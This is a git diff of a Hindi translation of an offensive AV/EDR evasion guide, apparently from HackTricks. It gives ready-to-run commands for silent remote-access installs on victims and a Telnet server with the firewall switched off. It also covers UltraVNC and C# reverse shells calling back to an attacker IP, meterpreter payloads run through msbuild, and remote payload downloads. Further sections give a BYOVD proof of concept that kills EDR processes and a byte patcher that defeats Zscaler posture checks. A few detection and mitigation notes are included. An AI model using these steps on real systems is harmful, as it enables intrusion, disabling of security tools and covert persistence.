+उदाहरण के लिए, `version.dll!VerQueryValueW` के लिए एक रैपर चार होस्ट पते पास करता है और बिट 2 तथा 3 (`0xC`) सेट करता है, क्योंकि वैल्यू पॉइंटर और लंबाई आठ-बाइट आउटपुट स्लॉट हैं। रैपर स्वयं सामान्य रहता है और DLL का नाम, एक्सपोर्ट नाम, तर्क तथा मास्क `wf_call_v2` को सौंप देता है; होस्ट पॉइंटर का अनुवाद करके नेटिव API को कॉल करता है।<sup>[[44]](#references)</sup>
 
 ```c
 uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
@@ -650,21 +650,21 @@ uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
 }
 ```
 
-### सीमाएँ और detection pivots
+### <span class="translation-source-anchor" id="limitations-and-detection-pivots"></span>सीमाएँ और पहचान के संकेत
 
-Reflection-heavy code, dynamic assembly loading, arbitrary native callbacks, और WASM memory में लौटाई गई complex x64 structures के लिए अब भी हर tool के लिए patches की ज़रूरत पड़ सकती है या वे पूरी तरह fail हो सकते हैं। Generic WASI Preview 2 sockets भी no-op stubs तक पहुँच सकते हैं, इसलिए supported tools protocol-specific host shims का उपयोग करते हैं। Feature parity मान लेने के बजाय हर command को native build के विरुद्ध validate करें।<sup>[[44]](#references)[[45]](#references)</sup>
+रिफ़्लेक्शन पर बहुत अधिक निर्भर कोड, डायनामिक असेंबली लोडिंग, मनमाने नेटिव कॉलबैक और WASM मेमोरी में लौटाई जाने वाली जटिल x64 संरचनाओं के लिए अब भी टूल-विशिष्ट पैच की ज़रूरत पड़ सकती है या वे पूरी तरह विफल हो सकते हैं। सामान्य WASI Preview 2 सॉकेट भी नो-ऑप स्टब तक पहुँच सकते हैं, इसलिए समर्थित टूल प्रोटोकॉल-विशिष्ट होस्ट शिम का उपयोग करते हैं। फ़ीचर समानता मान लेने के बजाय हर कमांड को नेटिव बिल्ड के विरुद्ध सत्यापित करें।<sup>[[44]](#references)[[45]](#references)</sup>
 
-यह technique payload को invisible बनाने के बजाय telemetry को दूसरी जगह shift करती है। Detection का pivot ऐसे PE पर हो सकता है जिसमें WASM module मौजूद हो या materialize हो रहा हो, Wazero-जैसा runtime behavior, असामान्य host/guest memory allocation और copying, generic direct Win32 dispatch, signing और PE-resource anomalies, साथ ही resulting API calls और network traffic। इसलिए CLR-load, AMSI या .NET ETW events का न होना इस बात का प्रमाण नहीं मानना चाहिए कि process benign है।<sup>[[44]](#references)</sup>
+यह तकनीक टेलीमेट्री को बदलती है, पेलोड को अदृश्य नहीं बनाती। पहचान का ध्यान ऐसे PE पर जा सकता है जिसमें WASM मॉड्यूल मौजूद हो या उसे बनाया जा रहा हो, Wazero-जैसा रनटाइम व्यवहार, होस्ट/गेस्ट मेमोरी का असामान्य आवंटन और कॉपी करना, सामान्य डायरेक्ट Win32 डिस्पैच, साइनिंग और PE-रिसोर्स की विसंगतियाँ, और साथ ही परिणामी API कॉल तथा नेटवर्क ट्रैफ़िक। इसलिए CLR-लोड, AMSI या .NET ETW इवेंट का न होना इस बात का प्रमाण नहीं मानना चाहिए कि कोई प्रक्रिया सुरक्षित है।<sup>[[44]](#references)</sup>
 
-## अन्य Programming Languages का उपयोग
+## <span class="translation-source-anchor" id="using-other-programming-languages"></span>अन्य प्रोग्रामिंग भाषाओं का उपयोग
 
-[**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins) में प्रस्तावित तरीके के अनुसार, compromised machine को **Attacker Controlled SMB share पर install किए गए interpreter environment तक access देकर** अन्य languages का उपयोग करके malicious code execute करना संभव है।
+जैसा कि [**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins) में प्रस्तावित है, संक्रमित मशीन को **हमलावर के नियंत्रण वाले SMB शेयर पर इंस्टॉल किए गए इंटरप्रेटर परिवेश तक पहुँच देकर अन्य भाषाओं में दुर्भावनापूर्ण कोड चलाना संभव है**।
 
-SMB share पर मौजूद Interpreter Binaries और environment तक access देने पर, आप compromised machine की **memory के भीतर इन languages में arbitrary code execute** कर सकते हैं।
+SMB शेयर पर इंटरप्रेटर बाइनरी और परिवेश तक पहुँच देकर आप संक्रमित मशीन की मेमोरी में इन भाषाओं में **मनमाना कोड चला सकते हैं**।
 
-Repo के अनुसार: Defender अब भी scripts scan करता है, लेकिन Go, Java, PHP आदि का उपयोग करके हमारे पास **static signatures को bypass करने के लिए अधिक flexibility** होती है। इन languages में random, unobfuscated reverse shell scripts के साथ किए गए tests सफल रहे हैं।
+रेपो के अनुसार: Defender अब भी स्क्रिप्ट स्कैन करता है, लेकिन Go, Java, PHP आदि का उपयोग करके हम **स्टैटिक सिग्नेचर से बचने के लिए अधिक लचीलापन** पाते हैं। इन भाषाओं में बिना अस्पष्ट किए गए रिवर्स-शेल स्क्रिप्ट को बेतरतीब ढंग से लेकर किए गए परीक्षण सफल रहे हैं।
 
-## Static-analysis evasion के लिए WebAssembly re-hosting
+## <span class="translation-source-anchor" id="webassembly-re-hosting-for-static-analysis-evasion"></span>स्टैटिक विश्लेषण से बचने के लिए WebAssembly री-होस्टिंग
 
 <a id="bridging-linear-memory-to-native-apis"></a>
 <a id="per-build-wasm-vm-polymorphism"></a>
@@ -674,73 +674,73 @@ Repo के अनुसार: Defender अब भी scripts scan करता
 virtualized-payload-execution.md#webassembly-re-hosting-for-static-analysis-evasion
 {{#endref}}
 
-## TokenStomping
+## <span class="translation-source-anchor" id="tokenstomping"></span>टोकन स्टॉम्पिंग
 
-Token stomping किसी security product, जैसे EDR या AV, के access token में हेरफेर करता है। Token के privileges कम करने से process चलता रह सकता है, जबकि उसे privileged inspection या remediation actions करने से रोका जा सकता है।
+टोकन स्टॉम्पिंग, EDR या AV जैसे सुरक्षा उत्पाद के एक्सेस टोकन में हेरफेर करता है। टोकन के विशेषाधिकार घटाने से प्रक्रिया चलती रह सकती है, जबकि उसे विशेषाधिकारयुक्त निरीक्षण या सुधारात्मक कार्रवाई करने से रोका जा सकता है।
 
-इसे रोकने के लिए, Windows **बाहरी processes** को security processes के tokens के handles लेने से रोक सकता है।
+इसे रोकने के लिए Windows सुरक्षा प्रक्रियाओं के टोकन पर हैंडल प्राप्त करने से **बाहरी प्रक्रियाओं को रोक** सकता है।
 
 - [**https://github.com/pwn1sher/KillDefender/**](https://github.com/pwn1sher/KillDefender/)
 - [**https://github.com/MartinIngesen/TokenStomp**](https://github.com/MartinIngesen/TokenStomp)
 - [**https://github.com/nick-frischkorn/TokenStripBOF**](https://github.com/nick-frischkorn/TokenStripBOF)
 
-## Trusted Software का उपयोग
+## <span class="translation-source-anchor" id="using-trusted-software"></span>विश्वसनीय सॉफ़्टवेयर का उपयोग
 
-### Chrome Remote Desktop
+### <span class="translation-source-anchor" id="chrome-remote-desktop"></span>Chrome रिमोट डेस्कटॉप
 
-[**इस ब्लॉग पोस्ट**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide) में बताए अनुसार, victim के PC पर Chrome Remote Desktop deploy करना और फिर उसका उपयोग करके उस पर takeover करना और persistence बनाए रखना आसान है:<sup>[[35]](#references)</sup>
-1. https://remotedesktop.google.com/ से download करें, "Set up via SSH" पर click करें, फिर MSI file download करने के लिए Windows की MSI file पर click करें।
-2. Victim पर installer को silently चलाएँ (admin आवश्यक है): `msiexec /i chromeremotedesktophost.msi /qn`
-3. Chrome Remote Desktop page पर वापस जाएँ और next पर click करें। Wizard आपसे authorize करने को कहेगा; आगे बढ़ने के लिए Authorize button पर click करें।
-4. दिए गए command को आवश्यक बदलावों के साथ execute करें: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (`--pin` parameter GUI का उपयोग किए बिना PIN सेट करता है)।
+जैसा कि [**इस ब्लॉग पोस्ट**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide) में बताया गया है, पीड़ित के PC पर Chrome Remote Desktop इंस्टॉल करना और फिर उसका नियंत्रण हासिल करके उस पर अपनी पहुँच बनाए रखना आसान है:<sup>[[35]](#references)</sup>
+1. https://remotedesktop.google.com/, से डाउनलोड करें, "Set up via SSH" पर क्लिक करें, फिर MSI फ़ाइल डाउनलोड करने के लिए Windows वाली MSI फ़ाइल पर क्लिक करें।
+2. पीड़ित के सिस्टम पर इंस्टॉलर को बिना किसी सूचना के चलाएँ (एडमिन अधिकार आवश्यक): `msiexec /i chromeremotedesktophost.msi /qn`
+3. Chrome Remote Desktop पेज पर वापस जाएँ और Next पर क्लिक करें। इसके बाद विज़ार्ड आपसे अनुमति देने को कहेगा; आगे बढ़ने के लिए Authorize बटन पर क्लिक करें।
+4. दिए गए कमांड में आवश्यक बदलाव करके उसे चलाएँ: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (`--pin` पैरामीटर GUI का इस्तेमाल किए बिना PIN सेट करता है)।
  
 
-## उन्नत Evasion
+## <span class="translation-source-anchor" id="advanced-evasion"></span>उन्नत बचाव-तकनीकें
 
 {{#ref}}
 virtualized-payload-execution.md
 {{#endref}}
 
-Evasion एक बहुत जटिल विषय है। कभी-कभी आपको एक ही system में telemetry के कई अलग-अलग sources पर ध्यान देना पड़ता है, इसलिए mature environments में पूरी तरह undetected रहना लगभग असंभव है।
+बचाव-तकनीकें एक बेहद जटिल विषय हैं। कभी-कभी आपको एक ही सिस्टम में टेलीमेट्री के कई अलग-अलग स्रोतों को ध्यान में रखना पड़ता है, इसलिए परिपक्व परिवेशों में पूरी तरह पकड़ में न आना लगभग असंभव है।
 
-आप जिस भी environment के विरुद्ध काम करेंगे, उसकी अपनी strengths और weaknesses होंगी।
+आप जिस भी परिवेश में काम करेंगे, उसकी अपनी खूबियाँ और कमज़ोरियाँ होंगी।
 
-मैं आपको अधिक Advanced Evasion techniques की शुरुआत करने के लिए [@ATTL4S](https://twitter.com/DaniLJ94) की यह talk देखने की सलाह देता हूँ।
+उन्नत बचाव-तकनीकों की शुरुआत करने के लिए, मैं आपको [@ATTL4S](https://twitter.com/DaniLJ94) की यह वार्ता देखने की पुरज़ोर सलाह देता हूँ।
 
 
 {{#ref}}
 https://vimeo.com/502507556?embedded=true&owner=32913914&source=vimeo_logo
 {{#endref}}
 
-यह [@mariuszbit](https://twitter.com/mariuszbit) की Evasion in Depth के बारे में एक और शानदार talk है।
+बचाव की विस्तृत रणनीतियों पर [@mariuszbit](https://twitter.com/mariuszbit) की यह एक और शानदार वार्ता भी है।
 
 
 {{#ref}}
 https://www.youtube.com/watch?v=IbA7Ung39o4
 {{#endref}}
 
-## **पुरानी Techniques**
+## <span class="translation-source-anchor" id="old-techniques"></span>**पुरानी तकनीकें**
 
-### **जाँचें कि Defender किन हिस्सों को malicious मानता है**
+### <span class="translation-source-anchor" id="check-which-parts-defender-finds-as-malicious"></span>**जाँचें कि Defender किन हिस्सों को दुर्भावनापूर्ण मानता है**
 
-आप [**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck) का उपयोग कर सकते हैं, जो binary के हिस्सों को **तब तक हटाता है** जब तक उसे **यह पता न चल जाए कि Defender किस हिस्से को malicious मान रहा है**, फिर उस हिस्से को आपके लिए अलग कर देता है।\
-**यही काम करने वाला** एक और tool [**avred**](https://github.com/dobin/avred) है, जो [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/) पर open web के ज़रिए यह service देता है।
+आप [**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck) का इस्तेमाल कर सकते हैं, जो **बाइनरी के हिस्सों को हटाता रहता है** , जब तक कि उसे **यह पता न चल जाए कि Defender किस हिस्से को** दुर्भावनापूर्ण मान रहा है, और फिर वह हिस्सा आपको अलग करके देता है।\
+यही **काम करने वाला एक और टूल है** [**avred**](https://github.com/dobin/avred)। यह सेवा [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/) पर वेब के ज़रिए उपलब्ध है।
 
-### **Telnet Server**
+### <span class="translation-source-anchor" id="telnet-server"></span>**Telnet सर्वर**
 
-Windows10 तक, सभी Windows versions में एक **Telnet server** आता था, जिसे आप (administrator के रूप में) इस तरह install कर सकते थे:
+Windows 10 तक, सभी Windows संस्करणों में एक **Telnet सर्वर** शामिल था, जिसे (एडमिन के रूप में) इस तरह इंस्टॉल किया जा सकता था:
 
 ```bash
 pkgmgr /iu:"TelnetServer" /quiet
 ```
 
-इसे सिस्टम शुरू होते ही **शुरू** होने के लिए सेट करें और अभी इसे **चलाएँ**:
+सिस्टम शुरू होने पर इसे **स्टार्ट** होने के लिए सेट करें और इसे अभी **चलाएँ** :
 
 ```bash
 sc config TlntSVR start= auto obj= localsystem
 ```
 
-**telnet port बदलें** (stealth) और firewall disable करें:
+**Telnet पोर्ट बदलें** (छिपकर काम करने के लिए) और फ़ायरवॉल बंद करें:
 
 ```
 tlntadmn config port=80
@@ -749,29 +749,29 @@ netsh advfirewall set allprofiles state off
 
 ### UltraVNC
 
-इसे यहाँ से डाउनलोड करें: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (आपको bin downloads चाहिए, setup नहीं)
+यहाँ से डाउनलोड करें: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (आपको bin डाउनलोड चाहिए, setup नहीं)।
 
-**HOST पर**: _**winvnc.exe**_ चलाएँ और server configure करें:
+**होस्ट पर**: _**winvnc.exe**_ चलाएँ और सर्वर कॉन्फ़िगर करें:
 
 - _Disable TrayIcon_ विकल्प सक्षम करें
-- _VNC Password_ में password सेट करें
-- _View-Only Password_ में password सेट करें
+- _VNC Password_ में पासवर्ड सेट करें
+- _केवल देखने के लिए पासवर्ड_ में पासवर्ड सेट करें
 
-फिर, binary _**winvnc.exe**_ और **नई बनाई गई** file _**UltraVNC.ini**_ को **victim** में ले जाएँ
+फिर, बाइनरी _**winvnc.exe**_ और **नई** बनाई गई फ़ाइल _**UltraVNC.ini**_ को **पीड़ित** के अंदर ले जाएँ
 
-#### **Reverse connection**
+#### <span class="translation-source-anchor" id="reverse-connection"></span>**रिवर्स कनेक्शन**
 
-**attacker** को अपने **host** में binary `vncviewer.exe -listen 5900` **चलानी** चाहिए, ताकि वह reverse **VNC connection** पाने के लिए **तैयार** रहे। फिर, **victim** में: winvnc daemon शुरू करें `winvnc.exe -run` और `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900` चलाएँ
+**हमलावर** को अपने **होस्ट** में बाइनरी `vncviewer.exe -listen 5900` **चलानी चाहिए** , ताकि वह रिवर्स **VNC कनेक्शन** प्राप्त करने के लिए **तैयार** हो। फिर, **पीड़ित** के सिस्टम में: winvnc डेमन शुरू करें `winvnc.exe -run` और चलाएँ `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900`
 
-**चेतावनी:** stealth बनाए रखने के लिए आपको कुछ काम नहीं करने चाहिए
+**चेतावनी:** गुप्त बने रहने के लिए आपको कुछ काम नहीं करने चाहिए
 
-- अगर `winvnc` पहले से चल रहा है, तो उसे शुरू न करें, वरना [popup](https://i.imgur.com/1SROTTl.png) दिखाई देगा। `tasklist | findstr winvnc` से जाँचें कि क्या यह चल रहा है
-- `winvnc` को उसी directory में `UltraVNC.ini` के बिना शुरू न करें, वरना [config window](https://i.imgur.com/rfMQWcf.png) खुल जाएगी
-- मदद के लिए `winvnc -h` न चलाएँ, वरना [popup](https://i.imgur.com/oc18wcu.png) दिखाई देगा
+- अगर `winvnc` पहले से चल रहा है, तो उसे शुरू न करें, वरना [पॉपअप](https://i.imgur.com/1SROTTl.png) दिखाई देगा। `tasklist | findstr winvnc` से जाँचें कि यह चल रहा है या नहीं
+- उसी डायरेक्टरी में `UltraVNC.ini` के बिना `winvnc` शुरू न करें, वरना [कॉन्फ़िगरेशन विंडो](https://i.imgur.com/rfMQWcf.png) खुल जाएगी
+- मदद के लिए `winvnc -h` न चलाएँ, वरना [पॉपअप](https://i.imgur.com/oc18wcu.png) दिखाई देगा
 
 ### GreatSCT
 
-इसे यहाँ से डाउनलोड करें: [https://github.com/GreatSCT/GreatSCT](https://github.com/GreatSCT/GreatSCT)
+यहाँ से डाउनलोड करें: [https://github.com/GreatSCT/GreatSCT](https://github.com/GreatSCT/GreatSCT)
 
 ```
 git clone https://github.com/GreatSCT/GreatSCT.git
@@ -793,27 +793,27 @@ generate #payload is the default name
 #This will generate a meterpreter xml and a rcc file for msfconsole
 ```
 
-अब `msfconsole -r file.rc` के साथ **lister शुरू करें** और यह **xml payload** **execute** करें:
+अब `msfconsole -r file.rc` से **लिस्टर शुरू करें** और **XML पेलोड** को **चलाएँ** :
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe payload.xml
 ```
 
-**मौजूदा Defender प्रोसेस को बहुत जल्दी terminate कर देगा।**
+**मौजूदा डिफेंडर प्रक्रिया को बहुत जल्दी समाप्त कर देगा।**
 
-### अपना reverse shell compile करना
+### <span class="translation-source-anchor" id="compiling-our-own-reverse-shell"></span>अपना रिवर्स शेल कंपाइल करना
 
 https://medium.com/@Bank_Security/undetectable-c-c-reverse-shells-fab4c0ec4f15
 
-#### पहला C# Revershell
+#### <span class="translation-source-anchor" id="first-c-revershell"></span>पहला C# रिवर्स शेल
 
-इसे इस कमांड से compile करें:
+इसे इस कमांड से कंपाइल करें:
 
 ```
 c:\windows\Microsoft.NET\Framework\v4.0.30319\csc.exe /t:exe /out:back2.exe C:\Users\Public\Documents\Back1.cs.txt
 ```
 
-इसके साथ इसका उपयोग करें:
+इसे इस तरह इस्तेमाल करें:
 
 ```
 back.exe <ATTACKER_IP> <PORT>
@@ -892,7 +892,7 @@ namespace ConnectBack
 }
 ```
 
-### C# कंपाइलर का उपयोग
+### <span class="translation-source-anchor" id="c-using-compiler"></span>C# कंपाइलर का उपयोग
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\Microsoft.Workflow.Compiler.exe REV.txt.txt REV.shell.txt
@@ -917,7 +917,7 @@ powershell -command "& { (New-Object Net.WebClient).DownloadFile('https://gist.g
 https://gist.github.com/BankSecurity/469ac5f9944ed1b8c39129dc0037bb8f
 {{#endref}}
 
-C# obfuscators की सूची: [https://github.com/NotPrab/.NET-Obfuscator](https://github.com/NotPrab/.NET-Obfuscator)
+C# ऑब्फ़स्केटर की सूची: [https://github.com/NotPrab/.NET-Obfuscator](https://github.com/NotPrab/.NET-Obfuscator)
 
 ### C++
 
@@ -934,11 +934,11 @@ i686-w64-mingw32-g++ prometheus.cpp -o prometheus.exe -lws2_32 -s -ffunction-sec
 - [http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html](http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html)
 - [http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/](http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/)
 
-### Injector बनाने के लिए Python का उपयोग करने का उदाहरण:
+### <span class="translation-source-anchor" id="using-python-for-build-injectors-example"></span>बिल्ड इंजेक्टर के उदाहरण के लिए Python का उपयोग:
 
 - [https://github.com/cocomelonc/peekaboo](https://github.com/cocomelonc/peekaboo)
 
-### अन्य टूल्स
+### <span class="translation-source-anchor" id="other-tools"></span>अन्य टूल
 
 ```bash
 # Veil Framework:
@@ -965,30 +965,30 @@ https://github.com/TheWover/donut
 https://github.com/praetorian-code/vulcan
 ```
 
-### और
+### <span class="translation-source-anchor" id="more"></span>और जानकारी
 
 - [https://github.com/Seabreg/Xeexe-TopAntivirusEvasion](https://github.com/Seabreg/Xeexe-TopAntivirusEvasion)
 
-## अपना Vulnerable Driver लाएँ (BYOVD) – Kernel Space से AV/EDR को खत्म करना
+## <span class="translation-source-anchor" id="bring-your-own-vulnerable-driver-byovd--killing-avedr-from-kernel-space"></span>अपना असुरक्षित ड्राइवर लाएँ (BYOVD) – कर्नेल स्पेस से AV/EDR को समाप्त करना
 
-Storm-2603 ने ransomware छोड़ने से पहले endpoint protections को disable करने के लिए **Antivirus Terminator** नाम की एक छोटी console utility का इस्तेमाल किया। यह tool अपना **vulnerable लेकिन *signed* driver** साथ लाता है और उसका दुरुपयोग करके privileged kernel operations करता है, जिन्हें Protected-Process-Light (PPL) AV services भी block नहीं कर सकतीं।<sup>[[12]](#references)</sup>
+Storm-2603 ने रैंसमवेयर डालने से पहले एंडपॉइंट सुरक्षा को निष्क्रिय करने के लिए **Antivirus Terminator** नामक एक छोटी कंसोल उपयोगिता का इस्तेमाल किया। यह टूल अपना **असुरक्षित, लेकिन *हस्ताक्षरित* ड्राइवर** साथ लाता है और विशेषाधिकार-प्राप्त कर्नेल ऑपरेशन करने के लिए इसका दुरुपयोग करता है, जिन्हें Protected-Process-Light (PPL) AV सेवाएँ भी रोक नहीं सकतीं।<sup>[[12]](#references)</sup>
 
-मुख्य बातें
-1. **Signed driver**: डिस्क पर भेजी गई file `ServiceMouse.sys` है, लेकिन binary Antiy Labs के “System In-Depth Analysis Toolkit” का वैध रूप से signed driver `AToolsKrnl64.sys` है। चूँकि इस driver पर Microsoft का valid signature है, इसलिए Driver-Signature-Enforcement (DSE) enabled होने पर भी यह load हो जाता है।
-2. **Service installation**:
+मुख्य निष्कर्ष
+1. **हस्ताक्षरित ड्राइवर**: डिस्क पर डिलीवर की गई फ़ाइल `ServiceMouse.sys` है, लेकिन बाइनरी Antiy Labs के “System In-Depth Analysis Toolkit” का वैध रूप से हस्ताक्षरित ड्राइवर `AToolsKrnl64.sys` है। ड्राइवर पर Microsoft का मान्य हस्ताक्षर होने के कारण, Driver-Signature-Enforcement (DSE) सक्षम होने पर भी यह लोड हो जाता है।
+2. **सेवा इंस्टॉलेशन**:
    ```powershell
    sc create ServiceMouse type= kernel binPath= "C:\Windows\System32\drivers\ServiceMouse.sys"
    sc start  ServiceMouse
    ```
-   पहली line driver को **kernel service** के रूप में register करती है और दूसरी उसे start करती है, ताकि `\\.\ServiceMouse` user land से accessible हो जाए।
-3. **driver द्वारा उपलब्ध कराए गए IOCTLs**
-   | IOCTL code | Capability                              |
+   पहली पंक्ति ड्राइवर को **कर्नेल सेवा** के रूप में पंजीकृत करती है और दूसरी उसे शुरू करती है, ताकि `\\.\ServiceMouse` यूज़र लैंड से उपलब्ध हो जाए।
+3. **ड्राइवर द्वारा उपलब्ध कराए गए IOCTL**
+   | IOCTL कोड | क्षमता                              |
    |-----------:|-----------------------------------------|
-   | `0x99000050` | PID के ज़रिए किसी भी process को terminate करना (Defender/EDR services को kill करने के लिए इस्तेमाल किया जाता है) |
-   | `0x990000D0` | disk पर किसी भी file को delete करना |
-   | `0x990001D0` | driver को unload करना और service को remove करना |
+   | `0x99000050` | PID द्वारा किसी भी प्रक्रिया को समाप्त करें (Defender/EDR सेवाओं को मारने के लिए उपयोग किया जाता है) |
+   | `0x990000D0` | डिस्क पर मौजूद किसी भी फ़ाइल को हटाएँ |
+   | `0x990001D0` | ड्राइवर को अनलोड करें और सेवा हटाएँ |
 
-   Minimal C proof-of-concept:
+   न्यूनतम C प्रूफ़-ऑफ़-कॉन्सेप्ट:
    ```c
    #include <windows.h>
    
@@ -1000,30 +1000,30 @@ Storm-2603 ने ransomware छोड़ने से पहले endpoint pro
        return 0;
    }
    ```
-4. **यह क्यों काम करता है**: BYOVD user-mode protections को पूरी तरह छोड़ देता है; kernel में execute होने वाला code *protected* processes को खोल सकता है, उन्हें terminate कर सकता है या kernel objects के साथ छेड़छाड़ कर सकता है—PPL/PP, ELAM या अन्य hardening features की परवाह किए बिना।
+4. **यह क्यों काम करता है**: BYOVD यूज़र-मोड सुरक्षा को पूरी तरह दरकिनार करता है; कर्नेल में चलने वाला कोड *सुरक्षित* प्रक्रियाओं को खोल सकता है, उन्हें समाप्त कर सकता है या PPL/PP, ELAM और अन्य सख्तीकरण सुविधाओं की परवाह किए बिना कर्नेल ऑब्जेक्ट्स के साथ छेड़छाड़ कर सकता है।
 
-Detection / Mitigation
-•  Microsoft की vulnerable-driver block list (`HVCI`, `Smart App Control`) enable करें, ताकि Windows `AToolsKrnl64.sys` को load करने से इनकार करे।
-•  नई *kernel* services के creation को monitor करें और alert दें, जब कोई driver world-writable directory से load हो या allow-list में मौजूद न हो।
-•  custom device objects के लिए user-mode handles और उसके बाद होने वाली suspicious `DeviceIoControl` calls पर नज़र रखें।
+पता लगाना / शमन
+• Microsoft की असुरक्षित-ड्राइवर ब्लॉक सूची सक्षम करें (`HVCI`, `Smart App Control`) ताकि Windows `AToolsKrnl64.sys` को लोड करने से इनकार कर दे।
+• नई *कर्नेल* सेवाओं के बनने पर निगरानी रखें और चेतावनी दें कि कोई ड्राइवर विश्व-लेखन-योग्य डायरेक्टरी से लोड हो रहा है या अनुमति-सूची में मौजूद नहीं है।
+•  कस्टम डिवाइस ऑब्जेक्ट्स के यूज़र-मोड हैंडल्स पर नज़र रखें, जिनके बाद संदिग्ध `DeviceIoControl` कॉल हों।
 
-### On-Disk Binary Patching के ज़रिए Zscaler Client Connector Posture Checks को Bypass करना
+### <span class="translation-source-anchor" id="bypassing-zscaler-client-connector-posture-checks-via-on-disk-binary-patching"></span>डिस्क पर मौजूद बाइनरी को पैच करके Zscaler Client Connector के डिवाइस-पोस्चर चेक को दरकिनार करना
 
-Zscaler का **Client Connector** device-posture rules को locally लागू करता है और परिणामों को अन्य components तक पहुँचाने के लिए Windows RPC पर निर्भर करता है। Design के दो कमजोर विकल्पों की वजह से पूरी तरह bypass करना संभव है:
+Zscaler का **Client Connector** डिवाइस-पोस्चर नियमों को स्थानीय रूप से लागू करता है और परिणामों को अन्य घटकों तक पहुँचाने के लिए Windows RPC पर निर्भर करता है। डिज़ाइन के दो कमजोर विकल्प पूर्ण बाईपास को संभव बनाते हैं:
 
-1. Posture evaluation **पूरी तरह client-side** होती है (server को एक boolean भेजा जाता है)।
-2. Internal RPC endpoints केवल यह validate करते हैं कि connecting executable **Zscaler द्वारा signed** है (`WinVerifyTrust` के ज़रिए)।<sup>[[11]](#references)</sup>
+1. पोश्चर का मूल्यांकन **पूरी तरह क्लाइंट-साइड** होता है (सर्वर को एक बूलियन भेजा जाता है)।
+2. आंतरिक RPC एंडपॉइंट केवल यह सत्यापित करते हैं कि कनेक्ट करने वाला एक्ज़ीक्यूटेबल **Zscaler द्वारा हस्ताक्षरित** है (`WinVerifyTrust` के ज़रिए)।<sup>[[11]](#references)</sup>
 
-**Disk पर चार signed binaries को patch करके**, इन दोनों mechanisms को निष्क्रिय किया जा सकता है:
+**डिस्क पर मौजूद चार हस्ताक्षरित बाइनरी में पैच लगाकर** , दोनों तंत्रों को निष्क्रिय किया जा सकता है:
 
-| Binary | Original logic patched | Result |
+| बाइनरी | मूल लॉजिक में पैच लगाया गया | परिणाम |
 |--------|------------------------|---------|
-| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | हमेशा `1` return करता है, इसलिए हर check compliant होता है |
-| `ZSAService.exe` | `WinVerifyTrust` को indirect call | NOP-ed ⇒ कोई भी process (भले ही unsigned हो) RPC pipes से bind कर सकती है |
-| `ZSATrayHelper.dll` | `verifyZSAServiceFileSignature()` | इसकी जगह `mov eax,1 ; ret` रखा गया |
-| `ZSATunnel.exe` | Tunnel पर integrity checks | Short-circuited |
+| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | हमेशा `1` लौटाता है, इसलिए हर जाँच अनुपालन में दिखाई देती है |
+| `ZSAService.exe` | `WinVerifyTrust` को अप्रत्यक्ष कॉल | NOP किया गया ⇒ कोई भी प्रक्रिया (हस्ताक्षरित न होने वाली भी) RPC पाइप से जुड़ सकती है |
+| `ZSATrayHelper.dll` | `verifyZSAServiceFileSignature()` | इसे `mov eax,1 ; ret` से बदला गया |
+| `ZSATunnel.exe` | टनल पर अखंडता-जाँच | शॉर्ट-सर्किट किया गया |
 
-Minimal patcher excerpt:
+पैचर का संक्षिप्त अंश:
 
 ```python
 pattern = bytes.fromhex("44 89 AC 24 80 02 00 00")
@@ -1039,21 +1039,21 @@ with open("ZSATrayManager.exe", "r+b") as f:
         f.write(replacement)
 ```
 
-After मूल फ़ाइलों को बदलने और service stack को रीस्टार्ट करने के बाद:
+मूल फ़ाइलें बदलने और सर्विस स्टैक को फिर से शुरू करने के बाद:
 
-* **सभी** posture checks **green/compliant** दिखाते हैं।
-* Unsigned या modified binaries नामित-pipe RPC endpoints (जैसे, `\\RPC Control\\ZSATrayManager_talk_to_me`) खोल सकते हैं।
-* Compromised host को Zscaler policies द्वारा परिभाषित internal network तक unrestricted access मिल जाता है।
+* पोश्चर की **सभी** जाँचें **हरी/अनुपालन में** दिखाई देती हैं।
+* बिना हस्ताक्षर वाली या संशोधित बाइनरी नामित-पाइप RPC एंडपॉइंट खोल सकती हैं (उदाहरण के लिए, `\\RPC Control\\ZSATrayManager_talk_to_me`)।
+* समझौता किया गया होस्ट, Zscaler नीतियों द्वारा परिभाषित आंतरिक नेटवर्क तक अप्रतिबंधित पहुँच प्राप्त कर लेता है।
 
-यह case study दिखाता है कि केवल client-side trust decisions और simple signature checks को कुछ byte patches से कैसे हराया जा सकता है।
+यह केस स्टडी दिखाती है कि केवल क्लाइंट-साइड पर किए गए भरोसे के फ़ैसलों और साधारण हस्ताक्षर-जाँचों को कुछ बाइट्स में पैच लगाकर कैसे हराया जा सकता है।
 
